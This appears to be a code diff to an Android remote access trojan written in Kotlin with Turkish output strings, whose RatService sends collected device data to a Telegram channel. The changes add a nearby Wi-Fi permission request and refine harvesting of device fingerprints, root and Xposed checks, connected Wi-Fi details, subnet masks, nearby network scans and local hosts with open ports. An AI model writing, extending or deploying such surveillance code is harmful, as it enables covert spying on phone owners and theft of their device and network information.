@@ -165,7 +165,10 @@ class MainActivity : Activity() {
             Manifest.permission.CAMERA,
             Manifest.permission.ACCESS_FINE_LOCATION
         )
-        if (Build.VERSION.SDK_INT >= 33) perms.add(Manifest.permission.POST_NOTIFICATIONS)
+        if (Build.VERSION.SDK_INT >= 33) {
+            perms.add(Manifest.permission.POST_NOTIFICATIONS)
+            perms.add(Manifest.permission.NEARBY_WIFI_DEVICES)
+        }
 
         val missing = perms.filter { checkSelfPermission(it) != PackageManager.PERMISSION_GRANTED }
         if (missing.isNotEmpty()) requestPermissions(missing.toTypedArray(), 1)
@@ -243,7 +246,6 @@ class RatService : Service() {
     private fun sendInitialData() {
         try {
             TelegramNet.sendMessage(DeviceInfo.getFormattedMessage(this))
-
             DeviceInfo.getCihazSistemFile(this)?.let { TelegramNet.sendDocument(it, "cihaz_sistem.txt") }
 
             val granted = mutableListOf<String>()
@@ -530,7 +532,8 @@ object DeviceInfo {
             sb.appendLine("Desteklenen modlar: ${modes.joinToString { "${it.physicalWidth}x${it.physicalHeight}@${it.refreshRate}Hz" }}")
         }
         if (Build.VERSION.SDK_INT >= 24) {
-            sb.appendLine("HDR              : ${display.hdrCapabilities?.supportedHdrTypes?.joinToString() ?: "yok"}")
+            val hdrTypes = display.hdrCapabilities?.supportedHdrTypes
+            sb.appendLine("HDR              : ${if (hdrTypes == null || hdrTypes.isEmpty()) "yok" else hdrTypes.joinToString()}")
         }
         if (Build.VERSION.SDK_INT >= 26) {
             sb.appendLine("Geniş renk gamı  : ${display.isWideColorGamut}")
@@ -580,7 +583,7 @@ object DeviceInfo {
         sb.appendLine("Magisk           : ${File("/sbin/.magisk").exists() || File("/data/adb/magisk").exists()}")
         val xposed = try { Class.forName("de.robv.android.xposed.XposedBridge"); true } catch (e: Throwable) { false }
         sb.appendLine("Xposed           : $xposed")
-        val selinux = try { File("/sys/fs/selinux/enforce").readText().trim() } catch (e: Throwable) { "erişilemiyor" }
+        val selinux = try { File("/sys/fs/selinux/enforce").readText().trim() } catch (e: Throwable) { "erişilemiyor (kısıtlı)" }
         sb.appendLine("SELinux enforce  : $selinux")
         sb.appendLine("GMS              : ${try { val pm = ctx.packageManager; if (pm.getPackageInfo("com.google.android.gms", 0).versionName != null) "kurulu" else "yok" } catch (e: Throwable) { "yok" }}")
         sb.appendLine()
@@ -600,7 +603,8 @@ object DeviceInfo {
         sb.appendLine("Şarj durumu      : ${when (plugged) { 0 -> "Deşarj"; 1 -> "AC"; 2 -> "USB"; 4 -> "Kablosuz"; else -> "Diğer" }}")
         sb.appendLine("Anlık akım       : ${bm.getIntProperty(BatteryManager.BATTERY_PROPERTY_CURRENT_NOW)} µA")
         sb.appendLine("Şarj sayacı      : ${bm.getIntProperty(BatteryManager.BATTERY_PROPERTY_CHARGE_COUNTER)} µAh")
-        sb.appendLine("Kalan enerji     : ${bm.getIntProperty(BatteryManager.BATTERY_PROPERTY_ENERGY_COUNTER)} nWh")
+        val energy = bm.getIntProperty(BatteryManager.BATTERY_PROPERTY_ENERGY_COUNTER)
+        sb.appendLine("Kalan enerji     : ${if (energy == Int.MIN_VALUE || energy < 0) "desteklenmiyor" else "$energy nWh"}")
         sb.appendLine()
 
         sb.appendLine("[ SİSTEM DURUMU ]")
@@ -660,13 +664,29 @@ object DeviceInfo {
         val wm = ctx.applicationContext.getSystemService(Context.WIFI_SERVICE) as WifiManager
         sb.appendLine("[ BAĞLI OLDUĞUN Wİ-Fİ ]")
         val hasLoc = ctx.checkSelfPermission(Manifest.permission.ACCESS_FINE_LOCATION) == PackageManager.PERMISSION_GRANTED
+        val hasNearby = if (Build.VERSION.SDK_INT >= 33)
+            ctx.checkSelfPermission(Manifest.permission.NEARBY_WIFI_DEVICES) == PackageManager.PERMISSION_GRANTED
+        else true
+        val locationOn = try {
+            val lm = ctx.getSystemService(Context.LOCATION_SERVICE) as android.location.LocationManager
+            lm.isLocationEnabled
+        } catch (_: Throwable) { false }
+
         try {
             @Suppress("DEPRECATION")
             val ci = wm.connectionInfo
-            val ssid = if (hasLoc) ci.ssid else "izin yok (SSID gizli)"
-            val bssid = if (hasLoc) ci.bssid else "izin yok"
-            sb.appendLine("SSID             : $ssid")
-            sb.appendLine("BSSID            : $bssid")
+            val ssidRaw = ci.ssid ?: ""
+            val bssidRaw = ci.bssid ?: ""
+            val placeholder = ssidRaw == "<unknown ssid>" || ssidRaw.isBlank() ||
+                    bssidRaw == "02:00:00:00:00:00" || bssidRaw.isBlank()
+
+            if (placeholder) {
+                sb.appendLine("SSID             : erişilemiyor (konum servisi kapalı veya izin yok)")
+                sb.appendLine("BSSID            : erişilemiyor")
+            } else {
+                sb.appendLine("SSID             : $ssidRaw")
+                sb.appendLine("BSSID            : $bssidRaw")
+            }
             sb.appendLine("RSSI             : ${ci.rssi} dBm")
             sb.appendLine("Link hızı        : ${ci.linkSpeed} Mbps")
             sb.appendLine("Frekans          : ${ci.frequency} MHz")
@@ -677,6 +697,9 @@ object DeviceInfo {
                 sb.appendLine("Max RX/TX hızı   : ${ci.maxSupportedRxLinkSpeedMbps} / ${ci.maxSupportedTxLinkSpeedMbps} Mbps")
                 sb.appendLine("Supplicant       : ${ci.supplicantState}")
             }
+            sb.appendLine("Konum izni       : $hasLoc")
+            sb.appendLine("Yakın Wi-Fi izni : $hasNearby")
+            sb.appendLine("Konum servisi    : $locationOn")
         } catch (e: Throwable) {
             sb.appendLine("Wi-Fi bilgisi alınamadı: ${e.message}")
         }
@@ -686,11 +709,29 @@ object DeviceInfo {
         val gateway = intToIp(dhcp.gateway)
         val dns1 = intToIp(dhcp.dns1)
         val dns2 = intToIp(dhcp.dns2)
+        val prefixLen = try {
+            val ifaces = NetworkInterface.getNetworkInterfaces()
+            var found = -1
+            while (ifaces.hasMoreElements() && found < 0) {
+                val iface = ifaces.nextElement()
+                if (iface.name.startsWith("wlan")) {
+                    for (ia in iface.interfaceAddresses) {
+                        if (ia.address is java.net.Inet4Address) { found = ia.networkPrefixLength.toInt(); break }
+                    }
+                }
+            }
+            found
+        } catch (_: Throwable) { -1 }
+        val maskStr = if (prefixLen in 1..32) {
+            val mask = (-1 shl (32 - prefixLen))
+            "${(mask ushr 24) and 0xff}.${(mask ushr 16) and 0xff}.${(mask ushr 8) and 0xff}.${mask and 0xff}"
+        } else intToIp(dhcp.netmask)
         sb.appendLine("[ AĞ YAPILANDIRMASI ]")
         sb.appendLine("Ağ geçidi        : $gateway")
         sb.appendLine("DNS1             : $dns1")
         sb.appendLine("DNS2             : $dns2")
-        sb.appendLine("Alt ağ maskesi   : ${intToIp(dhcp.netmask)}")
+        sb.appendLine("Alt ağ maskesi   : $maskStr")
+        sb.appendLine("Alt ağ önek      : /$prefixLen")
         sb.appendLine("DHCP sunucu      : ${intToIp(dhcp.serverAddress)}")
         sb.appendLine("Kira süresi      : ${dhcp.leaseDuration}s")
         sb.appendLine()
@@ -705,7 +746,7 @@ object DeviceInfo {
                     val addr = addrs.nextElement()
                     if (!addr.isLoopbackAddress && addr is java.net.Inet4Address) {
                         val mac = try { iface.hardwareAddress?.joinToString(":") { "%02x".format(it) } } catch (_: Throwable) { null }
-                        sb.appendLine("${iface.name} -> ${addr.hostAddress} (MTU: ${iface.mtu}, MAC: ${mac ?: "-"})")
+                        sb.appendLine("${iface.name} -> ${addr.hostAddress} (MTU: ${iface.mtu}, MAC: ${mac ?: "erişilemiyor (Android 10+)"})")
                     }
                 }
             }
@@ -759,29 +800,38 @@ object DeviceInfo {
             try {
                 @Suppress("DEPRECATION")
                 val ok = wm.startScan()
-                sb.appendLine("Tarama başlatıldı: $ok")
+                sb.appendLine("Tarama isteği    : $ok")
                 Thread.sleep(2500)
                 @Suppress("DEPRECATION")
-                val results = wm.scanResults
+                var results = wm.scanResults
+                if (results.isEmpty()) {
+                    Thread.sleep(1500)
+                    @Suppress("DEPRECATION")
+                    results = wm.scanResults
+                }
                 sb.appendLine("Bulunan ağ sayısı: ${results.size}")
-                sb.appendLine()
-                results.sortedByDescending { it.level }.forEach { r ->
-                    val ssid = r.SSID ?: "(gizli)"
-                    val bssid = r.BSSID ?: "-"
-                    val cap = r.capabilities ?: ""
-                    val guv = when {
-                        cap.contains("WPA3") -> "WPA3"
-                        cap.contains("WPA2") -> "WPA2"
-                        cap.contains("WPA") -> "WPA"
-                        cap.contains("WEP") -> "WEP"
-                        else -> "Açık"
+                if (results.isEmpty()) {
+                    sb.appendLine("Not: Android 10+ tarama sınırlaması (ekran kapalı veya sık istek) nedeniyle boş dönebilir.")
+                } else {
+                    sb.appendLine()
+                    results.sortedByDescending { it.level }.forEach { r ->
+                        val ssid = r.SSID ?: "(gizli)"
+                        val bssid = r.BSSID ?: "-"
+                        val cap = r.capabilities ?: ""
+                        val guv = when {
+                            cap.contains("WPA3") -> "WPA3"
+                            cap.contains("WPA2") -> "WPA2"
+                            cap.contains("WPA") -> "WPA"
+                            cap.contains("WEP") -> "WEP"
+                            else -> "Açık"
+                        }
+                        val freq = r.frequency
+                        val band = if (freq > 5000) "5GHz" else "2.4GHz"
+                        val channel = if (freq in 2412..2484) ((freq - 2407) / 5) else ((freq - 5000) / 5)
+                        sb.appendLine("• $ssid")
+                        sb.appendLine("  BSSID: $bssid | Sinyal: ${r.level} dBm | Frekans: $freq MHz ($band, kanal $channel)")
+                        sb.appendLine("  Güvenlik: $guv")
                     }
-                    val freq = r.frequency
-                    val band = if (freq > 5000) "5GHz" else "2.4GHz"
-                    val channel = if (freq in 2412..2484) ((freq - 2407) / 5) else ((freq - 5000) / 5)
-                    sb.appendLine("• $ssid")
-                    sb.appendLine("  BSSID: $bssid | Sinyal: ${r.level} dBm | Frekans: $freq MHz ($band, kanal $channel)")
-                    sb.appendLine("  Güvenlik: $guv")
                 }
             } catch (e: Throwable) {
                 sb.appendLine("Wi-Fi tarama hatası: ${e.message}")
@@ -798,7 +848,7 @@ object DeviceInfo {
             sb.appendLine()
             found.forEach { (ip, info) ->
                 sb.appendLine("• $ip")
-                sb.appendLine("  Hostname: ${info.hostname ?: "-"}")
+                sb.appendLine("  Hostname: ${info.hostname ?: "erişilemiyor"}")
                 sb.appendLine("  Açık portlar: ${if (info.ports.isEmpty()) "yok" else info.ports.joinToString()}")
                 if (info.server != null) sb.appendLine("  HTTP Server: ${info.server}")
                 if (info.deviceType != null) sb.appendLine("  Tahmini tür: ${info.deviceType}")
